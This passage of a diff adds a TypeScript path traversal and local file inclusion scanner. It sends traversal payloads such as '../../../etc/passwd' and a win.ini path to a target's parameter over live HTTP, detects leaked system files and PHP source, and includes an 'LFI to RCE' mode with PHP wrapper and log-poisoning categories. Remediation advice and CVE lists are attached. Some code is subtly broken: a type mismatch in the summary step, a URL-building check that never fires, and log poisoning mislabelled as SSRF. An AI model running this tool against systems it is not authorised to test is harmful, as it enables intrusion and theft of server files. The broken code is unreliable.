+   848→      }
+   849→    }
+   850→
+   851→    // Check Windows patterns
+   852→    for (const [fileName, pattern] of windowsPatterns) {
+   853→      if (targetFile.toLowerCase().includes(fileName.toLowerCase()) ||
+   854→          targetFile.toLowerCase().includes('windows') || targetFile.toLowerCase().includes('win')) {
+   855→        const match = responseBody.match(pattern);
+   856→        if (match && match[0]) {
+   857→          return {
+   858→            matched: true,
+   859→            evidence: match[0].substring(0, 300),
+   860→            pattern: pattern.source,
+   861→            detectedFile: fileName,
+   862→          };
+   863→        }
+   864→      }
+   865→    }
+   866→
+   867→    // Check all Windows patterns generically
+   868→    for (const [fileName, pattern] of this.windowsFileSignatures) {
+   869→      const match = responseBody.match(pattern);
+   870→      if (match && match[0]) {
+   871→        return {
+   872→          matched: true,
+   873→          evidence: match[0].substring(0, 300),
+   874→          pattern: pattern.source,
+   875→          detectedFile: fileName,
+   876→        };
+   877→      }
+   878→    }
+   879→
+   880→    return { matched: false, evidence: '', pattern: '', detectedFile: '' };
+   881→  }
+   882→
+   883→  /**
+   884→   * Check for base64 encoded file content in response
+   885→   */
+   886→  checkForBase64Content(responseBody: string): { found: boolean; decodedContent?: string } {
+   887→    // Look for substantial base64 strings
+   888→    const base64Pattern = /[A-Za-z0-9+/]{50,}={0,2}/g;
+   889→    const matches = responseBody.match(base64Pattern);
+   890→
+   891→    if (matches) {
+   892→      for (const match of matches) {
+   893→        try {
+   894→          const decoded = Buffer.from(match, 'base64').toString('utf-8');
+   895→          
+   896→          // Check if decoded content looks like a known file format
+   897→          if (/^root:.*:0:0:/m.test(decoded) || 
+   898→              /^\[fonts\]/im.test(decoded) ||
+   899→              /127\.0\.0\.1\s+localhost/m.test(decoded) ||
+   900→              /<\?php/m.test(decoded) ||
+   901→              /Linux version \d+/m.test(decoded)) {
+   902→            return {
+   903→              found: true,
+   904→              decodedContent: decoded.substring(0, 500),
+   905→            };
+   906→          }
+   907→        } catch {
+   908→          // Ignore decoding errors
+   909→        }
+   910→      }
+   911→    }
+   912→
+   913→    return { found: false };
+   914→  }
+   915→
+   916→  /**
+   917→   * Check for error messages that might indicate vulnerability
+   918→   */
+   919→  checkForErrors(responseBody: string): { hasError: boolean; errorMessages: string[] } {
+   920→    const errors: string[] = [];
+   921→
+   922→    for (const pattern of this.errorPatterns) {
+   923→      const match = responseBody.match(pattern);
+   924→      if (match && match[0]) {
+   925→        errors.push(match[0]);
+   926→      }
+   927→    }
+   928→
+   929→    return {
+   930→      hasError: errors.length > 0,
+   931→      errorMessages: errors.slice(0, 5), // Limit to 5 error messages
+   932→    };
+   933→  }
+   934→
+   935→  /**
+   936→   * Calculate confidence score based on response analysis
+   937→   */
+   938→  calculateConfidence(
+   939→    statusCode: number,
+   940→    responseBody: string,
+   941→    normalResponseSize: number,
+   942→    normalResponseTime: number,
+   943→    actualResponseTime: number,
+   944→    fileContentMatch: { matched: boolean },
+   945→    base64Check: { found: boolean },
+   946→    errorCheck: { hasError: boolean }
+   947→  ): number {
+   948→    let confidence = 0;
+   949→
+   950→    // Status code analysis
+   951→    if (statusCode === 200) confidence += 0.25;
+   952→    else if (statusCode === 301 || statusCode === 302) confidence += 0.15;
+   953→    else if (statusCode === 403) confidence += 0.2; // Access denied might mean file exists
+   954→    else if (statusCode === 500) confidence += 0.1; // Server error might indicate processing occurred
+   955→
+   956→    // Size difference from baseline
+   957→    const sizeDiff = Math.abs(responseBody.length - normalResponseSize);
+   958→    if (sizeDiff > 100 && sizeDiff < 100000) {
+   959→      confidence += Math.min(0.2, sizeDiff / 10000);
+   960→    }
+   961→
+   962→    // Content analysis - strongest indicator
+   963→    if (fileContentMatch.matched) {
+   964→      confidence += 0.35;
+   965→    }
+   966→
+   967→    // Error-based detection
+   968→    if (errorCheck.hasError) {
+   969→      confidence += 0.1;
+   970→    }
+   971→
+   972→    // Base64 content check
+   973→    if (base64Check.found) {
+   974→      confidence += 0.25;
+   975→    }
+   976→
+   977→    // Time-based analysis (blind LFI)
+   978→    const timeDiff = actualResponseTime - normalResponseTime;
+   979→    if (timeDiff > 2000) {
+   980→      confidence += 0.15;
+   981→    }
+   982→
+   983→    return Math.min(1.0, confidence);
+   984→  }
+   985→}
+   986→
+   987→// ============================================================================
+   988→// Production HTTP Client
+   989→// ============================================================================
+   990→
+   991→/**
+   992→ * HTTP client for making real requests to targets
+   993→ */
+   994→class HttpClient {
+   995→  private defaultHeaders: Record<string, string> = {
+   996→    'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36',
+   997→    'Accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,*/*;q=0.8',
+   998→    'Accept-Language': 'en-US,en;q=0.5',
+   999→    'Accept-Encoding': 'gzip, deflate',
+  1000→    'Connection': 'keep-alive',
+  1001→  };
+  1002→
+  1003→  private timeout: number;
+  1004→  private maxResponseSize: number;
+  1005→
+  1006→  constructor(timeout: number = 15000, maxResponseSize: number = 1048576) {
+  1007→    this.timeout = timeout;
+  1008→    this.maxResponseSize = maxResponseSize;
+  1009→  }
+  1010→
+  1011→  /**
+  1012→   * Make a real HTTP request
+  1013→   */
+  1014→  async request(
+  1015→    url: string,
+  1016→    method: string = 'GET',
+  1017→    headers?: Record<string, string>,
+  1018→    body?: string | null
+  1019→  ): Promise<{
+  1020→    status: number;
+  1021→    headers: Headers;
+  1022→    body: string;
+  1023→    time: number;
+  1024→    success: boolean;
+  1025→    error?: string;
+  1026→  }> {
+  1027→    const startTime = Date.now();
+  1028→
+  1029→    try {
+  1030→      const mergedHeaders = { ...this.defaultHeaders, ...headers };
+  1031→
+  1032→      const options: RequestInit = {
+  1033→        method,
+  1034→        headers: mergedHeaders,
+  1035→        redirect: 'follow',
+  1036→        signal: AbortSignal.timeout(this.timeout),
+  1037→      };
+  1038→
+  1039→      if (body && method !== 'GET') {
+  1040→        options.body = body;
+  1041→      }
+  1042→
+  1043→      const response = await fetch(url, options);
+  1044→
+  1045→      let responseBody = '';
+  1046→      try {
+  1047→        const contentType = response.headers.get('content-type') || '';
+  1048→        
+  1049→        if (contentType.includes('image') || contentType.includes('binary')) {
+  1050→          responseBody = `[Binary content: ${contentType}, Size: ${response.headers.get('content-length') || 'unknown'} bytes]`;
+  1051→        } else {
+  1052→          const buffer = await response.arrayBuffer();
+  1053→          responseBody = new TextDecoder().decode(buffer).substring(0, this.maxResponseSize);
+  1054→        }
+  1055→      } catch {
+  1056→        responseBody = '[Unable to read response body]';
+  1057→      }
+  1058→
+  1059→      const endTime = Date.now();
+  1060→
+  1061→      return {
+  1062→        status: response.status,
+  1063→        headers: response.headers,
+  1064→        body: responseBody,
+  1065→        time: endTime - startTime,
+  1066→        success: true,
+  1067→      };
+  1068→    } catch (error) {
+  1069→      const endTime = Date.now();
+  1070→
+  1071→      let errorMessage = 'Unknown error';
+  1072→      if (error instanceof Error) {
+  1073→        if (error.name === 'AbortError') {
+  1074→          errorMessage = `Request timed out after ${this.timeout}ms`;
+  1075→        } else {
+  1076→          errorMessage = error.message;
+  1077→        }
+  1078→      }
+  1079→
+  1080→      return {
+  1081→        status: 0,
+  1082→        headers: new Headers(),
+  1083→        body: '',
+  1084→        time: endTime - startTime,
+  1085→        success: false,
+  1086→        error: errorMessage,
+  1087→      };
+  1088→    }
+  1089→  }
+  1090→
+  1091→  /**
+  1092→   * Make a GET request
+  1093→   */
+  1094→  async get(url: string, headers?: Record<string, string>) {
+  1095→    return this.request(url, 'GET', headers);
+  1096→  }
+  1097→
+  1098→  /**
+  1099→   * Make a POST request
+  1100→   */
+  1101→  async post(url: string, headers?: Record<string, string>, body?: string) {
+  1102→    return this.request(url, 'POST', headers, body);
+  1103→  }
+  1104→}
+  1105→
+  1106→// ============================================================================
+  1107→// Main Scanner Class - Production Implementation
+  1108→// ============================================================================
+  1109→
+  1110→/**
+  1111→ * Path Traversal / LFI / RFI Vulnerability Scanner - Production Ready
+  1112→ */
+  1113→export class PathTraversalScanner {
+  1114→  private payloadDatabase: PayloadDatabase;
+  1115→  private patternMatcher: PatternMatcher;
+  1116→  private httpClient: HttpClient;
+  1117→  private config: Required<Omit<ScannerConfig, 'includeCategories' | 'excludeCategories'>> & {
+  1118→    includeCategories: PayloadCategory[];
+  1119→    excludeCategories: PayloadCategory[];
+  1120→  };
+  1121→
+  1122→  constructor(config: ScannerConfig) {
+  1123→    this.payloadDatabase = new PayloadDatabase();
+  1124→    this.patternMatcher = new PatternMatcher();
+  1125→    this.httpClient = new HttpClient(config.timeout || 15000);
+  1126→
+  1127→    this.config = {
+  1128→      targetUrl: config.targetUrl,
+  1129→      parameter: config.parameter || 'file',
+  1130→      method: config.method || 'GET',
+  1131→      headers: config.headers || {},
+  1132→      body: config.body || '',
+  1133→      timeout: config.timeout || 15000,
+  1134→      concurrency: config.concurrency || 10,
+  1135→      maxDepth: config.maxDepth || 10,
+  1136→      targetOS: config.targetOS || TargetOS.UNKNOWN,
+  1137→      includeCategories: config.includeCategories || [],
+  1138→      excludeCategories: config.excludeCategories || [],
+  1139→      enableTimeBasedDetection: config.enableTimeBasedDetection ?? true,
+  1140→      timeBasedThreshold: config.timeBasedThreshold || 5000,
+  1141→      followRedirects: config.followRedirects !== undefined ? config.followRedirects : true,
+  1142→      customPatterns: config.customPatterns || [],
+  1143→      maxPayloadsPerCategory: config.maxPayloadsPerCategory || 30,
+  1144→      verboseLogging: config.verboseLogging ?? false,
+  1145→    };
+  1146→  }
+  1147→
+  1148→  /**
+  1149→   * Run a full scan against the target with real HTTP requests
+  1150→   */
+  1151→  async scan(): Promise<ScanResult> {
+  1152→    const startTime = Date.now();
+  1153→
+  1154→    // Detect target OS if not specified
+  1155→    if (this.config.targetOS === TargetOS.UNKNOWN) {
+  1156→      this.config.targetOS = await this.detectTargetOS();
+  1157→    }
+  1158→
+  1159→    // Get filtered payloads
+  1160→    const payloads = this.payloadDatabase.getFiltered(
+  1161→      this.config.includeCategories.length > 0 ? this.config.includeCategories : undefined,
+  1162→      this.config.excludeCategories.length > 0 ? this.config.excludeCategories : undefined,
+  1163→      this.config.maxPayloadsPerCategory
+  1164→    );
+  1165→
+  1166→    // Get baseline response for comparison
+  1167→    const baseline = await this.getBaselineResponse();
+  1168→
+  1169→    const results: PayloadResult[] = [];
+  1170→    let vulnerabilitiesFound = 0;
+  1171→    const totalPayloadsTested = this.countTotalPayloads(payloads);
+  1172→
+  1173→    // Test each category
+  1174→    for (const [category, categoryPayloads] of payloads) {
+  1175→      if (this.config.verboseLogging) {
+  1176→        console.log(`[Path Traversal Scanner] Testing ${categoryPayloads.length} payloads of category: ${category}`);
+  1177→      }
+  1178→
+  1179→      const categoryResults = await this.testPayloads(category, categoryPayloads, baseline);
+  1180→      results.push(...categoryResults);
+  1181→      vulnerabilitiesFound += categoryResults.filter(r => r.vulnerable).length;
+  1182→    }
+  1183→
+  1184→    const scanDuration = Date.now() - startTime;
+  1185→
+  1186→    return {
+  1187→      target: this.config.targetUrl,
+  1188→      timestamp: new Date().toISOString(),
+  1189→      totalPayloadsTested,
+  1190→      vulnerabilitiesFound,
+  1191→      results,
+  1192→      summary: this.generateSummary(results, scanDuration),
+  1193→      targetOS: this.config.targetOS,
+  1194→      baselineResponse: baseline,
+  1195→    };
+  1196→  }
+  1197→
+  1198→  /**
+  1199→   * Quick scan with essential payloads only
+  1200→   */
+  1201→  async quickScan(): Promise<ScanResult> {
+  1202→    const quickConfig: ScannerConfig = {
+  1203→      ...this.config,
+  1204→      includeCategories: [
+  1205→        PayloadCategory.BASIC_TRAVERSAL,
+  1206→        PayloadCategory.URL_ENCODED,
+  1207→        PayloadCategory.COMMON_TARGETS,
+  1208→      ],
+  1209→      maxPayloadsPerCategory: 15,
+  1210→    };
+  1211→
+  1212→    const quickScanner = new PathTraversalScanner(quickConfig);
+  1213→    return quickScanner.scan();
+  1214→  }
+  1215→
+  1216→  /**
+  1217→   * Comprehensive scan including all categories
+  1218→   */
+  1219→  async comprehensiveScan(): Promise<ScanResult> {
+  1220→    return this.scan();
+  1221→  }
+  1222→
+  1223→  /**
+  1224→   * LFI to RCE focused scan
+  1225→   */
+  1226→  async lfiToRceScan(): Promise<ScanResult> {
+  1227→    const rceConfig: ScannerConfig = {
+  1228→      ...this.config,
+  1229→      includeCategories: [
+  1230→        PayloadCategory.LFI_TO_RCE,
+  1231→        PayloadCategory.PHP_WRAPPERS,
+  1232→        PayloadCategory.LOG_POISONING,
+  1233→        PayloadCategory.NULL_BYTE,
+  1234→        PayloadCategory.COMMON_TARGETS,
+  1235→      ],
+  1236→    };
+  1237→
+  1238→    const rceScanner = new PathTraversalScanner(rceConfig);
+  1239→    return rceScanner.scan();
+  1240→  }
+  1241→
+  1242→  /**
+  1243→   * Detect target OS based on responses
+  1244→   */
+  1245→  private async detectTargetOS(): Promise<TargetOS> {
+  1246→    try {
+  1247→      // Try Unix-specific file first
+  1248→      const unixPayload = '../../../etc/passwd';
+  1249→      const unixUrl = this.buildPayloadUrl(unixPayload);
+  1250→      const unixResponse = await this.httpClient.get(unixUrl, this.config.headers);
+  1251→
+  1252→      if (unixResponse.success && (unixResponse.body.includes('root:') || unixResponse.body.includes('nobody:'))) {
+  1253→        return TargetOS.UNIX;
+  1254→      }
+  1255→
+  1256→      // Try Windows-specific file
+  1257→      const winPayload = '..\\..\\..\\..\\winnt\\win.ini';
+  1258→      const winUrl = this.buildPayloadUrl(winPayload);
+  1259→      const winResponse = await this.httpClient.get(winUrl, this.config.headers);
+  1260→
+  1261→      if (winResponse.success && (winResponse.body.includes('[fonts]') || winResponse.body.includes('[extensions]'))) {
+  1262→        return TargetOS.WINDOWS;
+  1263→      }
+  1264→
+  1265→      return TargetOS.UNKNOWN;
+  1266→    } catch {
+  1267→      return TargetOS.UNKNOWN;
+  1268→    }
+  1269→  }
+  1270→
+  1271→  /**
+  1272→   * Get baseline response for comparison
+  1273→   */
+  1274→  private async getBaselineResponse(): Promise<BaselineInfo> {
+  1275→    try {
+  1276→      const baseUrl = this.config.targetUrl.split('?')[0];
+  1277→      const response = await this.httpClient.get(baseUrl, this.config.headers);
+  1278→
+  1279→      return {
+  1280→        statusCode: response.status,
+  1281→        bodyLength: response.body.length,
+  1282→        responseTime: response.time,
+  1283→        bodySnippet: response.body.substring(0, 500),
+  1284→      };
+  1285→    } catch {
+  1286→      return {
+  1287→        statusCode: 0,
+  1288→        bodyLength: 0,
+  1289→        responseTime: 0,
+  1290→        bodySnippet: '',
+  1291→      };
+  1292→    }
+  1293→  }
+  1294→
+  1295→  /**
+  1296→   * Build URL with payload injected (supports GET and POST)
+  1297→   */
+  1298→  private buildPayloadUrl(payload: string): string {
+  1299→    const baseUrl = this.config.targetUrl.split('?')[0];
+  1300→    
+  1301→    if (this.config.method === 'GET') {
+  1302→      const separator = baseUrl.includes('?') ? '&' : '?';
+  1303→      return `${baseUrl}${separator}${this.config.parameter}=${encodeURIComponent(payload)}`;
+  1304→    }
+  1305→
+  1306→    // For POST, return base URL - payload goes in body
+  1307→    return baseUrl;
+  1308→  }
+  1309→
+  1310→  /**
+  1311→   * Build POST body with payload injected
+  1312→   */
+  1313→  private buildPayloadBody(payload: string): string {
+  1314→    let body = this.config.body;
+  1315→
+  1316→    if (body && body.includes('{PAYLOAD}')) {
+  1317→      return body.replace('{PAYLOAD}', payload);
+  1318→    }
+  1319→
+  1320→    // Default form body
+  1321→    return `${this.config.parameter}=${encodeURIComponent(payload)}`;
+  1322→  }
+  1323→
+  1324→  /**
+  1325→   * Test a batch of payloads
+  1326→   */
+  1327→  private async testPayloads(
+  1328→    category: PayloadCategory,
+  1329→    payloads: string[],
+  1330→    baseline: BaselineInfo
+  1331→  ): Promise<PayloadResult[]> {
+  1332→    const results: PayloadResult[] = [];
+  1333→    const batchSize = this.config.concurrency;
+  1334→
+  1335→    for (let i = 0; i < payloads.length; i += batchSize) {
+  1336→      const batch = payloads.slice(i, i + batchSize);
+  1337→      const batchResults = await Promise.allSettled(
+  1338→        batch.map(payload => this.testSinglePayload(payload, category, baseline))
+  1339→      );
+  1340→
+  1341→      for (const result of batchResults) {
+  1342→        if (result.status === 'fulfilled') {
+  1343→          results.push(result.value);
+  1344→        }
+  1345→      }
+  1346→    }
+  1347→
+  1348→    return results;
+  1349→  }
+  1350→
+  1351→  /**
+  1352→   * Test a single payload with real HTTP request
+  1353→   */
+  1354→  private async testSinglePayload(
+  1355→    payload: string,
+  1356→    category: PayloadCategory,
+  1357→    baseline: BaselineInfo
+  1358→  ): Promise<PayloadResult> {
+  1359→    try {
+  1360→      const url = this.buildPayloadUrl(payload);
+  1361→      const startTime = Date.now();
+  1362→
+  1363→      let response;
+  1364→
+  1365→      if (this.config.method === 'POST') {
+  1366→        const postBody = this.buildPayloadBody(payload);
+  1367→        response = await this.httpClient.post(url, this.config.headers, postBody);
+  1368→      } else {
+  1369→        response = await this.httpClient.get(url, this.config.headers);
+  1370→      }
+  1371→
+  1372→      const responseTime = Date.now() - startTime;
+  1373→
+  1374→      if (!response.success) {
+  1375→        return {
+  1376→          payload,
+  1377→          category,
+  1378→          vulnerable: false,
+  1379→          confidence: 0,
+  1380→          evidence: response.error,
+  1381→          testedUrl: url,
+  1382→        };
+  1383→      }
+  1384→
+  1385→      // Analyze response for file content
+  1386→      const fileContentMatch = this.patternMatcher.checkForFileContent(
+  1387→        response.body,
+  1388→        payload,
+  1389→        this.config.targetOS
+  1390→      );
+  1391→
+  1392→      // Check for base64 encoded content
+  1393→      const base64Check = this.patternMatcher.checkForBase64Content(response.body);
+  1394→
+  1395→      // Check for error messages
+  1396→      const errorCheck = this.patternMatcher.checkForErrors(response.body);
+  1397→
+  1398→      // Calculate confidence score
+  1399→      const confidence = this.patternMatcher.calculateConfidence(
+  1400→        response.status,
+  1401→        response.body,
+  1402→        baseline.bodyLength,
+  1403→        baseline.responseTime,
+  1404→        responseTime,
+  1405→        fileContentMatch,
+  1406→        base64Check,
+  1407→        errorCheck
+  1408→      );
+  1409→
+  1410→      // Determine if vulnerable
+  1411→      const isVulnerable = this.determineVulnerability(
+  1412→        response,
+  1413→        fileContentMatch,
+  1414→        base64Check,
+  1415→        errorCheck,
+  1416→        confidence,
+  1417→        responseTime
+  1418→      );
+  1419→
+  1420→      return {
+  1421→        payload,
+  1422→        category,
+  1423→        vulnerable: isVulnerable,
+  1424→        confidence,
+  1425→        evidence: fileContentMatch.evidence || base64Check.decodedContent || errorCheck.errorMessages.join('; ') || undefined,
+  1426→        responseCode: response.status,
+  1427→        responseSize: response.body.length,
+  1428→        responseTime,
+  1429→        matchedPattern: fileContentMatch.pattern || undefined,
+  1430→        detectedFile: fileContentMatch.detectedFile || undefined,
+  1431→        responseBodySnippet: response.body.substring(0, 1000),
+  1432→        testedUrl: url,
+  1433→      };
+  1434→    } catch (error) {
+  1435→      return {
+  1436→        payload,
+  1437→        category,
+  1438→        vulnerable: false,
+  1439→        confidence: 0,
+  1440→        evidence: error instanceof Error ? error.message : 'Unknown error',
+  1441→      };
+  1442→    }
+  1443→  }
+  1444→
+  1445→  /**
+  1446→   * Determine if the response indicates a vulnerability
+  1447→   */
+  1448→  private determineVulnerability(
+  1449→    response: { status: number; body: string; time: number },
+  1450→    fileContentMatch: { matched: boolean },
+  1451→    base64Check: { found: boolean },
+  1452→    errorCheck: { hasError: boolean },
+  1453→    confidence: number,
+  1454→    responseTime: number
+  1455→  ): boolean {
+  1456→    // High confidence direct match is definitive
+  1457→    if (fileContentMatch.matched && confidence >= 0.5) {
+  1458→      return true;
+  1459→    }
+  1460→
+  1461→    // Base64 encoded content is strong indicator
+  1462→    if (base64Check.found && confidence >= 0.4) {
+  1463→      return true;
+  1464→    }
+  1465→
+  1466→    // Time-based detection for blind LFI
+  1467→    if (this.config.enableTimeBasedDetection && responseTime > this.config.timeBasedThreshold) {
+  1468→      return confidence >= 0.3;
+  1469→    }
+  1470→
+  1471→    // Error-based detection with moderate confidence
+  1472→    if (errorCheck.hasError && confidence >= 0.45) {
+  1473→      return true;
+  1474→    }
+  1475→
+  1476→    // High confidence overall
+  1477→    if (confidence >= 0.7) {
+  1478→      return true;
+  1479→    }
+  1480→
+  1481→    return false;
+  1482→  }
+  1483→
+  1484→  /**
+  1485→   * Count total payloads across all categories
+  1486→   */
+  1487→  private countTotalPayloads(payloads: Map<PayloadCategory, string[]>): number {
+  1488→    let total = 0;
+  1489→    for (const [, categoryPayloads] of payloads) {
+  1490→      total += categoryPayloads.length;
+  1491→    }
+  1492→    return total;
+  1493→  }
+  1494→
+  1495→  /**
+  1496→   * Generate scan summary
+  1497→   */
+  1498→  private generateSummary(results: PayloadResult[], duration: number): ScanSummary {
+  1499→    const byCategory: Record<string, { tested: number; found: number }> = {};
+  1500→    const bySeverity: Record<Severity, number> = {
+  1501→      critical: 0,
+  1502→      high: 0,
+  1503→      medium: 0,
+  1504→      low: 0,
+  1505→      info: 0,
+  1506→    };
+  1507→
+  1508→    for (const result of results) {
+  1509→      // Category stats
+  1510→      if (!byCategory[result.category]) {
+  1511→        byCategory[result.category] = { tested: 0, found: 0 };
+  1512→      }
+  1513→      byCategory[result.category].tested++;
+  1514→      if (result.vulnerable) {
+  1515→        byCategory[result.category].found++;
+  1516→
+  1517→        // Severity classification
+  1518→        if (result.confidence >= 0.85) bySeverity.critical++;
+  1519→        else if (result.confidence >= 0.7) bySeverity.high++;
+  1520→        else if (result.confidence >= 0.5) bySeverity.medium++;
+  1521→        else if (result.confidence >= 0.3) bySeverity.low++;
+  1522→        else bySeverity.info++;
+  1523→      }
+  1524→    }
+  1525→
+  1526→    // Top vulnerabilities
+  1527→    const topVulnerabilities = results
+  1528→      .filter(r => r.vulnerable)
+  1529→      .sort((a, b) => b.confidence - a.confidence)
+  1530→      .slice(0, 10);
+  1531→
+  1532→    // Generate vulnerability reports
+  1533→    const vulnerabilities = this.generateVulnerabilities(results);
+  1534→
+  1535→    return {
+  1536→      byCategory,
+  1537→      bySeverity,
+  1538→      topVulnerabilities,
+  1539→      scanDuration: duration,
+  1540→      vulnerabilities,
+  1541→    };
+  1542→  }
+  1543→
+  1544→  /**
+  1545→   * Generate vulnerability reports from scan results
+  1546→   */
+  1547→  generateVulnerabilities(scanResult: ScanResult): Vulnerability[] {
+  1548→    const vulnerabilities: Vulnerability[] = [];
+  1549→
+  1550→    for (const result of scanResult.results.filter(r => r.vulnerable)) {
+  1551→      const vuln: Vulnerability = {
+  1552→        id: `PT-${Date.now()}-${Math.random().toString(36).substr(2, 9)}`,
+  1553→        type: this.getVulnType(result.category),
+  1554→        severity: this.getSeverityFromConfidence(result.confidence),
+  1555→        title: this.generateTitle(result),
+  1556→        description: this.generateDescription(result),
+  1557→        payload: result.payload,
+  1558→        evidence: result.evidence || 'No evidence captured',
+  1559→        confidence: result.confidence,
+  1560→        remediation: this.getRemediation(result.category),
+  1561→        cveReferences: this.getCVEs(result.category),
+  1562→        owaspCategory: this.getOWASPCategory(result.category),
+  1563→      };
+  1564→
+  1565→      vulnerabilities.push(vuln);
+  1566→    }
+  1567→
+  1568→    return vulnerabilities;
+  1569→  }
+  1570→
+  1571→  private getVulnType(category: PayloadCategory): string {
+  1572→    switch (category) {
+  1573→      case PayloadCategory.LFI_TO_RCE:
+  1574→      case PayloadCategory.PHP_WRAPPERS:
+  1575→        return 'LFI-to-RCE';
+  1576→      case PayloadCategory.LOG_POISONING:
+  1577→        return 'Log Poisoning';
+  1578→      case PayloadCategory.WINDOWS_SPECIFIC:
+  1579→        return 'Windows Path Traversal';
+  1580→      default:
+  1581→        return 'Path Traversal/LFI';
+  1582→    }
+  1583→  }
+  1584→
+  1585→  private getSeverityFromConfidence(confidence: number): Severity {
+  1586→    if (confidence >= 0.85) return Severity.CRITICAL;
+  1587→    if (confidence >= 0.7) return Severity.HIGH;
+  1588→    if (confidence >= 0.5) return Severity.MEDIUM;
+  1589→    if (confidence >= 0.3) return Severity.LOW;
+  1590→    return Severity.INFO;
+  1591→  }
+  1592→
+  1593→  private generateTitle(result: PayloadResult): string {
+  1594→    const osPrefix = this.config.targetOS === TargetOS.WINDOWS ? 'Windows ' : '';
+  1595→    const categoryNames: Record<PayloadCategory, string> = {
+  1596→      [PayloadCategory.BASIC_TRAVERSAL]: 'Basic Path Traversal',
+  1597→      [PayloadCategory.URL_ENCODED]: 'URL-Encoded Path Traversal',
+  1598→      [PayloadCategory.DOUBLE_URL_ENCODED]: 'Double URL-Encoded Path Traversal',
+  1599→      [PayloadCategory.NULL_BYTE]: 'Null Byte Injection',
+  1600→      [PayloadCategory.UTF8_OVERLONG]: 'UTF-8 Overlong Encoding Bypass',
+  1601→      [PayloadCategory.WINDOWS_SPECIFIC]: `${osPrefix}Specific Path Traversal`,
+  1602→      [PayloadCategory.LFI_TO_RCE]: 'Local File Inclusion to RCE',
+  1603→      [PayloadCategory.PHP_WRAPPERS]: 'PHP Wrapper Exploitation',
+  1604→      [PayloadCategory.COMMON_TARGETS]: 'Sensitive File Disclosure',
+  1605→      [PayloadCategory.LOG_POISONING]: 'Log Injection/Poisoning',
+  1606→      [PayloadCategory.ENCODING_BYPASS]: 'Encoding Bypass Technique',
+  1607→      [PayloadCategory.FILTER_EVASION]: 'Filter Evasion Technique',
+  1608→    };
+  1609→
+  1610→    return `${categoryNames[result.category]} Detected`;
+  1611→  }
+  1612→
+  1613→  private generateDescription(result: PayloadResult): string {
+  1614→    return `A ${this.getVulnType(result.category)} vulnerability was detected using payload "${result.payload.substring(0, 50)}${result.payload.length > 50 ? '...' : ''}". Confidence score: ${(result.confidence * 100).toFixed(1)}%. Evidence: ${result.evidence || 'None captured'}`;
+  1615→  }
+  1616→
+  1617→  private getRemediation(category: PayloadCategory): string {
+  1618→    const remediations: Record<PayloadCategory, string> = {
+  1619→      [PayloadCategory.BASIC_TRAVERSAL]: 'Implement strict input validation. Use allowlists for file paths. Sanitize user input by removing "../" sequences. Use basename() or realpath() functions.',
+  1620→      [PayloadCategory.URL_ENCODED]: 'Decode and validate all URL-encoded input before processing. Use canonicalization after decoding.',
+  1621→      [PayloadCategory.DOUBLE_URL_ENCODED]: 'Apply recursive decoding until no more encoded sequences are found, then validate.',
+  1622→      [PayloadCategory.NULL_BYTE]: 'Strip null bytes from all user input before processing. Configure web server to reject requests containing null bytes.',
+  1623→      [PayloadCategory.UTF8_OVERLONG]: 'Reject invalid UTF-8 sequences. Use strict UTF-8 validation. Normalize all Unicode input.',
+  1624→      [PayloadCategory.WINDOWS_SPECIFIC]: 'Validate both forward and backward slashes. Implement platform-independent path handling.',
+  1625→      [PayloadCategory.LFI_TO_RCE]: 'Disable dangerous PHP wrappers (php://, data://, etc.) in php.ini. Set allow_url_include=off. Use chroot jails.',
+  1626→      [PayloadCategory.PHP_WRAPPERS]: 'Configure disable_functions in php.ini. Disable php://filter, php://input, data:// wrappers. Use open_basedir restriction.',
+  1627→      [PayloadCategory.COMMON_TARGETS]: 'Move sensitive files outside web root. Use proper file permissions. Implement access controls.',
+  1628→      [PayloadCategory.LOG_POISONING]: 'Sanitize all data written to logs. Do not write raw user input to log files. Use structured logging.',
+  1629→      [PayloadCategory.ENCODING_BYPASS]: 'Normalize all input to a single encoding before validation. Reject ambiguous inputs.',
+  1630→      [PayloadCategory.FILTER_EVASION]: 'Use positive security model (allowlist instead of blocklist). Implement defense in depth.',
+  1631→    };
+  1632→
+  1633→    return remediations[category] || 'Review and sanitize all user-supplied input. Implement proper input validation and output encoding.';
+  1634→  }
+  1635→
+  1636→  private getCVEs(category: PayloadCategory): string[] {
+  1637→    const cveMap: Record<PayloadCategory, string[]> = {
+  1638→      [PayloadCategory.BASIC_TRAVERSAL]: ['CVE-2019-5418', 'CVE-2020-8191'],
+  1639→      [PayloadCategory.URL_ENCODED]: ['CVE-2019-5418'],
+  1640→      [PayloadCategory.DOUBLE_URL_ENCODED]: ['CVE-2018-16656'],
+  1641→      [PayloadCategory.NULL_BYTE]: ['CVE-2006-1542', 'CVE-2007-6580'],
+  1642→      [PayloadCategory.UTF8_OVERLONG]: ['CVE-2008-1488'],
+  1643→      [PayloadCategory.WINDOWS_SPECIFIC]: ['CVE-2018-16656', 'CVE-2020-17518'],
+  1644→      [PayloadCategory.LFI_TO_RCE]: ['CVE-2019-8933', 'CVE-2020-8191', 'CVE-2021-41773'],
+  1645→      [PayloadCategory.PHP_WRAPPERS]: ['CVE-2019-11043', 'CVE-2021-41773'],
+  1646→      [PayloadCategory.COMMON_TARGETS]: ['CVE-2019-5418', 'CVE-2020-8191'],
+  1647→      [PayloadCategory.LOG_POISONING]: ['CVE-2018-1271', 'CVE-2021-22205'],
+  1648→      [PayloadCategory.ENCODING_BYPASS]: ['CVE-2019-5418'],
+  1649→      [PayloadCategory.FILTER_EVASION]: ['CVE-2019-5418'],
+  1650→    };
+  1651→
+  1652→    return cveMap[category] || [];
+  1653→  }
+  1654→
+  1655→  private getOWASPCategory(category: PayloadCategory): string {
+  1656→    switch (category) {
+  1657→      case PayloadCategory.LFI_TO_RCE:
+  1658→      case PayloadCategory.PHP_WRAPPERS:
+  1659→        return 'A03:2021-Injection';
+  1660→      case PayloadCategory.LOG_POISONING:
+  1661→        return 'A10:2021-Server-Side Request Forgery';
+  1662→      default:
+  1663→        return 'A01:2021-Broken Access Control';
+  1664→    }
+  1665→  }
+  1666→
+  1667→  /**
+  1668→   * Get available payload categories
+  1669→   */
+  1670→  static getCategories(): PayloadCategory[] {
+  1671→    return Object.values(PayloadCategory);
+  1672→  }
+  1673→
+  1674→  /**
+  1675→   * Get payload counts per category
+  1676→   */
+  1677→  static getPayloadCounts(): Record<PayloadCategory, number> {
+  1678→    const db = new PayloadDatabase();
